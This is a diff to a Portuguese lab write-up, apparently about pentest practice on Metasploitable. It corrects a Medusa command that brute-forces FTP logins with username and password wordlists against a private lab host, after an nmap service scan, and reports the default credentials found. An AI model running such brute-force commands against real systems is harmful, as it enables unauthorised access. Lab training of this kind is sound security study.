@@ -37,7 +37,7 @@ nmap -sV -p 21,22,80,139,445 192.168.56.102
 Com as portas abertas no Metasploitable, rodei o Medusa apontando para o módulo `ftp` usando as duas wordlist:
 
 ```bash
-medusa -h 192.168.56.102 -U usuarios.txt -senhas.txt -M ftp -t 6
+medusa -h 192.168.56.102 -U usuarios.txt -P senhas.txt -M ftp -t 6
 ```
 
 Depois do teste ele achou o usuário `msfadmin` e a senha `msfadmin`. Depois fiz a confirmação pelo comando `ftp 192.168.56.102` e realmente entrou.
